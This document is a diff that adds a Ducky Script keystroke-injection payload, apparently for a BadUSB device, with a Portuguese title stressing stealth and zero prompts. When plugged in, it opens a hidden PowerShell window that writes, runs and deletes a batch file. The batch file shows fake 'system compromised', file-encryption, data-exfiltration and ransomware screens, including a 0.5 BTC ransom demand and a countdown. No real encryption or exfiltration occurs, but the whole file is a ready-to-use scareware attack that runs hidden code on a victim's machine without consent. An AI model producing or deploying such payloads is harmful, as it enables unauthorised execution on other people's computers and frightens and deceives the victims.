@@ -1,0 +1,8 @@
+REM Title: HACKeado STEALTH EMBEDDED - Sem Downloads
+REM 100% auto-contido, zero prompts
+
+DELAY 4000
+GUI r
+DELAY 1500
+STRING powershell -nop -w h -c "[io.file]::WriteAllText('$env:tmp\\hack.bat','@echo off`ncolor 0a`ntitle SISTEMA COMPROMETIDO`ncls`necho ========================================`necho *** ACESSO NAO AUTORIZADO DETECTADO ***`necho ========================================`ntimeout 2^>nul`necho [HACKER] Iniciando exploit...`ntimeout 3^>nul`necho [STATUS] 127.0.0.1 - Conexao estabelecida`ntimeout 2^>nul`necho [STATUS] Bypass UAC: OK [100^^%%]`necho [PROGRESSO] Hackeando arquivos:`necho          [          ] 0^^%%`ntimeout 1^>nul`necho          [██        ] 20^^%%`ntimeout 1^>nul`necho          [████      ] 40^^%%`ntimeout 1^>nul`necho          [██████    ] 60^^%%`ntimeout 1^>nul`necho          [████████  ] 80^^%%`ntimeout 1^>nul`necho          [██████████] 100^^%%`necho [AVISO] 47.892 arquivos CRIPTOGRAFADOS`ntimeout 2^>nul`necho [AVISO] Dados EXFILTRADOS para 185.13.45.67`nstart cmd /t:0c /k \"title DADOS VAZANDO & color 0c & cls & echo =================================== & echo *** EXTRACAO ATIVA *** & echo =================================== & echo [FTP] senhas.txt [OK] & timeout 2^>nul & echo [FTP] cpf.jpg [OK] & timeout 2^>nul & echo [FTP] cartao.pdf [OK] & timeout 3^>nul & echo [AVISO] IP EXPOSTO & timeout /t 999 /nobreak^>nul\"`nstart cmd /t:0b /k \"title RANSOMWARE & color 0b & cls & echo ^$^^^$ ARQUIVOS CRIPTOGRAFADOS ^$^^$^ & echo Pague 0.5 BTC & for /l %%i in (60,-1,1) do @(cls & echo RESTART EM %%i SEGUNDOS^! & color 0%%i & timeout /t 1^>nul)\"'); cmd /k $env:tmp\\hack.bat; rm $env:tmp\\hack.bat"
+ENTER
